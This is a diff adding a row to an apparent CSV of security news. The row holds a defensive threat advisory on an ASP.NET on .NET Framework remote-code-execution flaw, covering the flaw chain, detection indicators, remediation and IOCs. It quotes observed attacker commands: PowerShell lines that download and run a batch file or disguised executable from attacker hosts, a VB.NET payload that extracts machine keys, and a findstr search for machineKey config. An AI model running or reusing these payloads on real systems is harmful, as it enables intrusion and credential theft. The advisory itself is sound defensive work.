@@ -1,4 +1,547 @@
 ID,Story,Date,Category,Vendor,Source,Modules,Type,Title,Link,Context,Full Text
+af0f0fa12bf0,747ae08aa600,2026-12-09 23:29 UTC,Vulnerabilities & Patching,Arctic Wolf,Arctic Wolf Blog,Vulnerability Management; Threat Intelligence,Article,"NemesIIS (CVE-2026-142748), Unauthenticated Remote Code Execution in ASP.NET on .NET Framework, Exploited Within Hours of Disclosure",https://arcticwolf.com/resources/blog/nemesiis-cve-2026-142748-unauthenticated-remote-code-execution-in-asp-net-on-net-framework-exploited/,Arctic Wolf Detection Coverage Arctic Wolf maintains layered detection coverage for activity associated with NemesIIS exploitation through a combination of first-party...,"Executive Summary
+
+Arctic Wolf has observed successful exploitation of CVE-2026-142748 (NemesIIS), a critical-severity vulnerability impacting the ASP.NET component of the .NET Framework. Following successful exploitation, threat actors have executed commands to enumerate compromised systems, attempted to retrieve ASP.NET machine key configurations, and searched for credentials, API keys, and other sensitive information.
+
+On December 8, 2026, Microsoft released security updates addressing CVE-2026-142748, which carries a CVSS v3.1 base score of 9.8. The vulnerability allows unauthenticated threat actors to execute code on vulnerable Windows servers running Internet Information Services (IIS) through a specially crafted HTTP request. Because the vulnerability affects the underlying ASP.NET framework, a server does not need to host a custom application to be vulnerable.
+
+Searchlight demonstrated exploitation against a fresh Windows installation with IIS and ASP.NET enabled and the default website unchanged. Exploitation attempts were reported as early as 23:22 UTC on December 8, initially involving commercial attack surface scanners. Broader exploitation activity followed around 07:00 UTC on December 9, after a working exploit request became publicly available. Shortly after, CISA added CVE-2026-142748 to its Known Exploited Vulnerabilities (KEV) catalog.
+
+Organizations should prioritize applying the December 2026 .NET Framework security updates and restarting impacted servers. Organizations with evidence of compromise should also investigate potential credential and ASP.NET machine key exposure, as patching alone does not remediate an existing compromise.
+
+Key Takeaways
+
+Widespread exploitation attempts: Arctic Wolf observed 34,794 HTTP events spanning 124 payload families associated with CVE-2026-142748 exploitation attempts as of publication. The first identifiable attempt appeared in Arctic Wolf telemetry at approximately 07:20 UTC on December 9, 2026.
+
+Confirmed post-exploitation activity: Arctic Wolf observed successful compromises involving system reconnaissance, searches for credentials and application secrets, and additional malware activity. Observed payloads included remote access tooling and cryptocurrency miners.
+
+Potential persistence beyond patching: Threat actors attempted to retrieve ASP.NET machine keys and write ASPX web shells, potentially enabling further compromise after the underlying vulnerability is patched. Available HTTP telemetry does not establish successful machine key extraction or web-shell deployment.
+
+Pre-authentication code execution: The attack needs no credentials and no user interaction. A crafted URL path causes ASP.NET to compile and run threat actor-supplied VB.NET code.
+
+Conditions apply: Several researchers report that legacy path handling must be active. That mode is on by default for applications that target .NET Framework versions older than 4.6.2. Searchlight states that no non-default configuration is needed against a default IIS site. The share of production applications that avoid this condition has not been measured.
+
+Details of the Vulnerability
+
+CVE-2026-142748 is classified as CWE-94 (Improper Control of Generation of Code). ASP.NET compiles .aspx pages into source code on first request, then builds and caches the result. According to Microsoft, specially crafted characters in a request’s URL path can break out of compiler directives in the generated source, so the server compiles and runs attacker-controlled code. The bug is a logic flaw chain and does not rely on memory corruption.
+
+There are three flaws that each have limited effect alone:
+
+A legacy path normalization behavior in the .NET Framework collapses a segment of three or more dots into a parent-directory reference. A path-length check normally catches this, but a long enough path bypasses it.
+
+A stale query-string pointer in the cookie-less session handling code moves part of the query string into the path. This lets traversal sequences and a character that ASP.NET normally rejects reach the code that builds the page.
+
+The VB.NET code generator writes the file name into a source comment without escaping it. Typographic quotation marks and the Unicode line separator, both legal in Windows file names, close the string and add attacker statements.
+
+A default .aspx file in the Windows component store (WinSxS) serves as the target. It has no language declaration, so ASP.NET compiles it as VB.NET. Because this file exists on standard Windows installations, an attacker does not need to know anything about the hosted application. The injected code runs when the compiled class is first used, before the request ends in an error.
+
+Affected Products
+
+Microsoft lists .NET Framework 3.5 and 4.6.2 through 4.8.1 across Windows Server 2016 through 2025 and a range of Windows 10 and Windows 11 releases. ASP.NET Core, .NET 5 and later, and Azure App Service on Linux are not affected.
+
+Framework line
+
+Fixed version (per Microsoft’s CVE record)
+
+.NET Framework 3.5
+
+2.0.50727.8990, 2.0.50727.9077 or 2.0.50727.9192, depending on Windows release
+
+.NET Framework 4.6.2 to 4.7.2
+
+4.7.4152.0
+
+.NET Framework 4.8
+
+4.8.4813.0
+
+.NET Framework 4.8.1
+
+4.8.9366.0
+
+Searchlight states that Windows Server 2012 and 2012 R2 are also vulnerable. Microsoft’s record and the December release notes list no update for those systems.
+
+Exploitation in the Wild
+
+Arctic Wolf observed widespread attempts to exploit CVE-2026-142748 on December 9, 2026, a day after public disclosure of the vulnerability. The first identifiable code-injection attempt appeared in Arctic Wolf telemetry at approximately 07:20 UTC. Over the following hours, activity expanded to include thousands of requests targeting internet-facing ASP.NET applications, with payloads ranging from simple execution checks to attempts to establish persistent access and retrieve sensitive application secrets.
+
+Figure 1: Widespread exploitation attempts were observed on December 9, 2026, a day after vulnerability disclosure.
+
+Across the analyzed telemetry, Arctic Wolf identified 34,794 HTTP events, representing 124 payload families. The most prevalent requests generally attempted to establish whether arbitrary code could execute on the targeted server. Some inserted recognizable markers into HTTP response headers, while others executed Windows commands such as whoami to identify the application’s execution context.
+
+Exploitation attempts were not limited to validation. Arctic Wolf also identified payloads designed to write ASPX web shells, extract ASP.NET cryptographic keys, and retrieve additional code through PowerShell.
+
+Command Execution and Payload Delivery
+
+The first wave of observed payloads focused on establishing whether the vulnerability could execute attacker-controlled code. Some injected short VB.NET routines that set response headers such as X-Marker: hackedhacked (similar to the command example provided in the initial technical write-up for this vulnerability), while others ran hostname or whoami and returned the output in the HTTP response. More flexible variants accepted commands through an X-Cmd header, request parameter, or User-Agent value, turning the same exploit into a reusable command-execution interface rather than a single fixed test.
+
+In compromised IIS environments, w3wp.exe initiated ASP.NET compilation of VB.NET payloads using vbc.exe and cvtres.exe. In some instances, secondary processes such as cmd.exe were subsequently spawned to run follow-on commands.
+
+Arctic Wolf also observed command lines designed to retrieve and run additional files after code execution. Several PowerShell commands downloaded a batch file to C:\ProgramData\b.bat, attempted to run it, and then removed the file.
+
+powershell -c $b='C:\ProgramData\b.bat'; (New-Object System.Net.WebClient).DownloadFile('hxxp://180.71.194[.]241:4999/s',$b); & $b; Remove-Item -Force $b
+
+Figure 2: Condensed representative batch-file download, execution, and cleanup sequence; formatting normalized for readability.
+
+Additional commands attempted to place an executable named svchost.exe beneath a temporary directory and start it. One variant used Invoke-WebRequest, while another included fallback download methods using BITS and certutil. The filename imitates a legitimate Windows process, but the temporary directory and external download source distinguish the attempted deployment from normal system activity.
+
+Invoke-WebRequest -Uri 'https[:]//kaquanhao[.]oss-cn-hongkong[.]aliyuncs[.]com/svchost.exe' -OutFile '%TEMP%\mjPPoTab\svchost.exe' start """" /b ""%TEMP%\mjPPoTab\svchost.exe""
+
+Figure 3: Selected download-and-launch commands from observed activity.
+
+In one representative IIS compromise, w3wp.exe spawned PowerShell, which retrieved a second-stage script from 149.104.111[.]71. Endpoint evidence recorded a masqueraded svchost.exe executable running from C:\Windows\Temp, subsequent ipconfig execution, and outbound beaconing. The investigation did not independently establish the initial HTTP entry point, so this case illustrates confirmed malicious activity through an IIS worker process rather than definitive attribution to NemesIIS.
+
+Targeting ASP.NET Secrets and Persistent Access
+
+A small but consequential set of payloads attempted to retrieve ASP.NET cryptographic material. These included requests for system.web/machineKey configuration, ValidationKey values, and internal runtime-generated keys through reflection against HttpRuntime.s_autogenKeys.
+
+#If P=0 End Sub Shared Sub New Dim r=HttpContext.Current.Response r.Headers(“X-VulTriggered”)=“True” r.BinaryWrite(GetType(HttpRuntime).GetField(“s_autogenKeys”,40).GetValue(Nothing)) r.End End Sub Sub R(__ctrl) #Const P=1 #EndIf
+
+Figure 4: An example VB.NET payload’s attempts to extract ASP.NET machine keys via the HTTP Runtime Context.
+
+Other observed commands searched .NET Framework configuration files for machineKey entries. These approaches differ in implementation but share the objective of locating keys used by ASP.NET applications for cryptographic protections.
+
+findstr /s /i /c:""machineKey"" ""C:\Windows\Microsoft.NET\Framework64\v4.0.30319\Config\*.config""
+
+Figure 5: Observed search for machine-key configuration in .NET Framework configuration files.
+
+If usable keys are recovered, the implications can outlast the initial vulnerability. Depending on application configuration and how keys are used, an attacker may be able to forge or manipulate protected application data even after the server is patched. This is why investigation and rotation of exposed keys matter alongside remediation. The HTTP payload dataset establishes extraction attempts, not successful disclosure of usable keys.
+
+Other payloads attempted to write ASPX files, including files such as resp1a2b3.aspx and nms_k7p.aspx, using attacker-controlled request content. If successfully created in executable web locations, these files could provide a separate access path after the original flaw is fixed.
+
+Detecting Exploitation Attempts
+
+The request is a GET with no body and no unusual headers. The signal is in the URL path. Defenders have published these indicators:
+
+A very long path, padded beyond roughly 259 characters.
+
+Segments of three dots (/…/).
+
+A cookieless session token at the start of the path, such as (X( or (S(.
+
+Typographic or fullwidth double quotation marks and the Unicode line separator U+2028, typically percent-encoded in UTF-8 (for example %E2%80%9C, %E2%80%9D, %E2%80%A8) and in some cases in older %u style encodings.
+
+NET keywords or statements embedded in the path, such as Shared Sub New.
+
+A reference to WinSxS or aspnet_webadmin.
+
+A ..? sequence followed by backslash traversals, often logged in the URI stem rather than the query.
+
+IIS logs the decoded path, which makes these indicators visible in cs-uri-stem. Network sensors see them only where traffic is unencrypted or terminated at a device that decrypts it. Corelight has published Zeek and Suricata detections, and Microsoft, Akamai and other providers have published WAF rules. Rules keyed to one encoding can miss others, so normalize or decode before matching.
+
+Interim Guidance
+
+Microsoft advises installing the latest .NET Framework update on servers that host ASP.NET applications, restarting them, and updating third-party ASP.NET applications to versions that include the fix. Verify the component package KBs or the framework build number, not the offering KB.
+
+For servers that cannot be patched yet:
+
+Restrict outbound connections from IIS servers to destinations required for legitimate application functionality. Arctic Wolf observed threat actors attempting to retrieve additional payloads from external infrastructure following exploitation. While egress filtering does not prevent initial exploitation or the disclosure of ASP.NET machine keys through HTTP responses, it can limit subsequent malware downloads and outbound connections.
+
+Apply the custom WAF rules Microsoft published for Azure Front Door and Azure Application Gateway, or the equivalent from your CDN or WAF vendor. Microsoft states these complement patching, and do not replace it.
+
+Consider disabling legacy path handling for applications that tolerate it. VulnCheck suggests setting System.IO.UseLegacyPathHandling to false. Test first, because older applications can depend on the legacy behavior.
+
+Restrict access to the server, for example, behind a pre-authentication proxy or VPN, so anonymous internet traffic cannot reach it.
+
+For hosted or containerized Windows workloads, check Microsoft’s guidance on whether the platform applies the update. Custom Windows container images generally need to be rebuilt on a patched base image and redeployed.
+
+For internet-facing servers that were exposed and unpatched on or after Dec. 8:
+
+Search IIS logs for the indicators above.
+
+Review process creation events for exe child processes.
+
+Look for new files in web roots, new local accounts and scheduled tasks, and unexpected outbound DNS from the server.
+
+Rotate secrets that the application pool identity can read, such as connection strings, API keys, and ASP.NET machine keys. Stolen machine keys can remain exploitable after patching; see Microsoft’s machine-key rotation guidance for SharePoint Server.
+
+Conclusion
+
+CVE-2026-142748 combines a default platform component, a single unauthenticated request, a public exploit, and active scanning within hours of disclosure. Internet-facing IIS servers running ASP.NET on .NET Framework face the highest risk and should be patched first and reviewed for compromise. Internal servers are exposed to any attacker who already has a foothold, which makes them an urgent second priority. Of particular concern is the targeting of ASP.NET machine keys, which could allow attackers to compromise applications even after the underlying vulnerability has been patched.
+
+Despite the variety of payloads, these attacks leave recognizable traces across network and endpoint telemetry, including suspicious ASP.NET compilation, command execution through IIS worker processes, and unexpected outbound connections. Organizations should prioritize patching exposed systems, investigate evidence of successful exploitation, and rotate potentially compromised secrets, including ASP.NET machine keys.
+
+We will update this brief as more information becomes available.
+
+How Arctic Wolf Protects Its Customers
+
+Arctic Wolf is committed to ending cyber risk, and when active campaigns are identified, we move quickly to protect our customers. We have leveraged threat intelligence around this threat activity to enhance detections in the Aurora® Superintelligence Platform, subject to customer environment and available telemetry.
+
+As this campaign develops, Arctic Wolf may refine detections for additional indicators of compromise and techniques leveraged by this threat.
+
+Product Protections
+
+How Arctic Wolf helps you respond to NemesIIS
+
+Patching is the first step, but it isn’t the whole story. A flaw like NemesIIS raises three questions for security teams. Where are we exposed? Have we fixed it? Can we detect exploitation behavior? We help customers answer all three questions.
+
+Find every server that needs the fix
+
+You can’t patch a server you don’t know about. IIS servers often sit outside the official inventory because they were spun up for a project or a test or simply forgotten. Aurora® Attack Surface Management continuously discovers assets across on-premises and cloud environments, so those hidden servers come into view. Customers can open the dashboard linked in our security bulletin to see which assets NemesIIS may impact. It also shows whether security controls are in place on those servers.
+
+Patch and confirm it worked
+
+Aurora® Vulnerability Management turns vulnerability discovery into action. Customers can see impacted assets in the Risks dashboard based on results from an agent-based scan. If you don’t see a NemesIIS record, it may mean you don’t run IIS or have already applied Microsoft’s patch.
+
+Get expert help if you suspect a compromise
+
+Patching closes the door, but it doesn’t tell you whether someone walked through it first. If your logs show suspicious activity before you apply the update, Arctic Wolf can help your organization respond quickly.
+
+The power of shift-left protection
+
+Bring Arctic Wolf’s threat intelligence directly into your defensive stack to accelerate detection and prevention across your environment. Drawing from the same intelligence sources and analysis used by the Arctic Wolf SOC to defend more than 10,000 customers, automated threat intelligence feeds provide timely, actionable indicators of compromise (IOCs) and threat context.
+
+Native integration with SIEM, EDR, firewalls, and other security controls enables proactive threat blocking and enhanced detection coverage against emerging threats such as NemesIIS.
+
+Arctic Wolf Detection Coverage
+
+Arctic Wolf maintains layered detection coverage for activity associated with NemesIIS exploitation through a combination of first-party detections and third-party security integrations. Observed alerts provide visibility into exploitation-related behaviors, web shell execution, anomalous IIS worker process activity, command execution, system discovery, credential access and privilege escalation. If credential theft has already taken place, Arctic Wolf has detection coverage designed to alert when secrets are used to access cloud accounts.
+
+If you believe you have been compromised or have an urgent matter, get in touch with the Arctic Wolf Incident Response team. We then help restore your business systems so you can get back to work.
+
+Indicators of Compromise (IOCs)
+
+NOTE: This report contains sensitive technical indicators intended for defensive use. Do not use these indicators or techniques for offensive purposes.
+
+Indicator
+
+Type
+
+Context
+
+149.104.111[.]71
+
+Network infrastructure
+
+Payload delivery and beaconing; /x; /nw.exe; /hit; reported :8090
+
+180.71.194[.]241:4999
+
+Network infrastructure
+
+Batch-file hosting; /s
+
+180.71.194[.]241:5999
+
+Network infrastructure
+
+Batch-file hosting; /s
+
+134.255.225[.]217:8082
+
+Network infrastructure
+
+Batch/config hosting; /get/9BA1ySBQj8/sb.bat; /get/IQUdpHFmpA/tesst.json
+
+kaquanhao[.]oss-cn-hongkong.aliyuncs[.]com
+
+Network infrastructure
+
+Executable hosting; /svchost.exe
+
+132.243.175[.]158:8008
+
+Network infrastructure
+
+Executable hosting; /FinalNimAgent.exe
+
+888317[.]xyz
+
+Network infrastructure
+
+Reported C2 domain; Reported resolution: 172.67.170[.]157 (shared CDN address)
+
+td-pool-01[.]f1push-eino[.]workers[.]dev
+
+Network infrastructure
+
+Associated infrastructure; Linked to malicious svchost.exe
+
+186.190.215[.]154
+
+Network infrastructure
+
+Reported suspicious IP; Role not established
+
+211.167.38[.]218
+
+Network infrastructure
+
+Exploitation source; Sent PowerShell-downloader exploit requests
+
+211.167.38[.]226
+
+Network infrastructure
+
+Exploitation source; Sent PowerShell-downloader exploit requests
+
+webhook[.]site/*
+
+Network infrastructure
+
+Legitimate webhook testing service abused during reconnaissance and exfiltration.
+
+ntfy[.]sh/*
+
+Network infrastructure
+
+Legitimate notification service abused during reconnaissance and exfiltration. Attempted data collection; Script constructs chunked POST destination
+
+f004643fe2538eae4051661e0a567498d46c81c934bf0e0a8ea2ed454e39cc41
+
+SHA-256
+
+Malicious svchost.exe associated with /nw.exe
+
+C:\Windows\Temp\svchost.exe
+
+Executable
+
+Masqueraded second-stage payload; separate miner-related observations use similar path
+
+C:\Windows\Temp\.X83d322-u
+
+File artifact
+
+Observed after svchost.exe execution
+
+C:\ProgramData\b.bat
+
+Batch file
+
+Downloaded, executed or attempted, then removed
+
+C:\ProgramData\pwsh.exe
+
+Executable
+
+PowerShell binary at atypical location
+
+C:\ProgramData\netsvc\config.json
+
+Configuration
+
+Downloaded as tesst.json
+
+iis2.exe / FinalNimAgent.exe
+
+Executable
+
+Renamed downloaded Nim-based agent
+
+C:\inetpub\wwwroot\ant.aspx
+
+Web shell
+
+Reported JScript/AntSword-compatible shell
+
+resp1a2b3.aspx
+
+ASPX file-write targets
+
+Payload attempts
+
+nms_k7p.aspx
+
+ASPX file-write targets
+
+Payload attempts
+
+a.txt
+
+File-write target
+
+Application images directory
+
+o.txt
+
+Output files
+
+HTTP command-output readback
+
+o_dc9a93.txt
+
+Output files
+
+HTTP command-output readback
+
+n1407d89c.txt
+
+Output files
+
+HTTP command-output readback
+
+%TEMP%\o
+
+Output files/pattern
+
+Captured stdout/stderr or HTTP readback
+
+%TEMP%\e
+
+Output files/pattern
+
+Captured stdout/stderr or HTTP readback
+
+C:\Windows\TEMP\o_[a-z0-9]{6}.txt
+
+Output files/pattern
+
+Captured stdout/stderr or HTTP readback
+
+%TEMP%\mjPPoTab\svchost.exe
+
+Executable drop targets
+
+Observed download-and-run command lines
+
+%TEMP%\wiLpaAn7\svchost.exe
+
+Executable drop targets
+
+Observed download-and-run command lines
+
+C:\inetpub\wwwroot\r399db.txt
+
+Data staging
+
+SQL/application discovery output
+
+svc_iis*
+
+Local account/pattern
+
+Reported backdoor account; wildcard is hunting pattern
+
+X-Marker: hackedhacked
+
+HTTP / exploitation artifact
+
+Exploit validation headers
+
+X-NemesIIS
+
+HTTP / exploitation artifact
+
+Exploit validation headers
+
+X-VulTriggered
+
+HTTP / exploitation artifact
+
+Exploit validation headers
+
+X-Cmd
+
+HTTP / exploitation artifact
+
+Command/file-path input headers
+
+X-P
+
+HTTP / exploitation artifact
+
+Request and output markers
+
+X-Rid
+
+HTTP / exploitation artifact
+
+Request and output markers
+
+X-Proof
+
+HTTP / exploitation artifact
+
+Request and output markers
+
+X-Whoami
+
+HTTP / exploitation artifact
+
+Request and output markers
+
+X-Out
+
+HTTP / exploitation artifact
+
+Request and output markers
+
+nemesiis-probe.aspx
+
+HTTP / exploitation artifact
+
+Exploit probe paths, not necessarily files
+
+NonexistantProbe.aspx.js
+
+HTTP / exploitation artifact
+
+Exploit probe paths, not necessarily files
+
+Probe.ashx
+
+HTTP / exploitation artifact
+
+Exploit probe paths, not necessarily files
+
+iisstart.htm.js
+
+HTTP / exploitation artifact
+
+Exploit probe paths, not necessarily files
+
+NEMESIIS-RCE:
+
+HTTP / exploitation artifact
+
+Execution and output markers
+
+NEMESIISr1vuo00
+
+HTTP / exploitation artifact
+
+Execution and output markers
+
+NEMESIISr1vuo01
+
+HTTP / exploitation artifact
+
+Execution and output markers
+
+NEMESIIS-END
+
+HTTP / exploitation artifact
+
+Execution and output markers
+
+App_Web_*.vb file creation by w3wp.exe, paired with vbc.exe and cvtres.exe execution
+
+HTTP / exploitation artifact
+
+ASP.NET compilation artifacts; correlate with w3wp.exe and suspicious commands
+
+Additional Resources
+
+Arctic Wolf Incident Response homepage
+
+Microsoft Azure Network Security Blog: Addressing CVE-2026-142748
+
+Microsoft Security Response Center: CVE-2026-142748
+
+Searchlight Cyber: NemesIIS advisory
+
+Wiz: NemesIIS analysis and exploitation observations
+
+watchTowr: NemesIIS FAQ
+
+Picus Security: technical explanation
+
+GreyNoise Visualizer: NemesIIS tracker
+
+CVE record
+
+Legal disclaimer: Attribution reflects Arctic Wolf Labs’ assessment as of the report period and may evolve with new evidence. References to threat actor identity, nexus, and intent are analytical judgments, not statements of legal fact. This alert is provided for informational purposes only and does not constitute a guarantee of detection or prevention. Defensive effectiveness varies by environment, configuration, and available telemetry."
 15bf945a922e,15bf945a922e,2026-12-08 17:00 UTC,General Security News,Arctic Wolf,Arctic Wolf Blog,AI Security,Article,Behind the Matrix: Arctic Wolf and the Shift Toward Autonomous Security Operations,https://arcticwolf.com/resources/blog/behind-the-matrix-arctic-wolf-and-the-shift-toward-autonomous-security-operations/,"As attackers increasingly leverage AI to develop new techniques and exploit emerging vulnerabilities, rapidly translating threat intelligence into operational detections may...","Andrew Aken (AVP & Principal Advisor)​, Sofia Ali (Practice Director & Principal Analyst)​ | QKS Group
 
 Imagine a security analyst beginning the day with hundreds of alerts awaiting investigation. While some may indicate genuine threats, many result from routine activities or behavior that appears suspicious without being malicious. Identifying which events matter requires analysts to examine evidence across multiple tools, connect related activities, and understand the context behind each alert. Despite significant advances in threat detection, this investigative workload continues to consume valuable SOC resources.
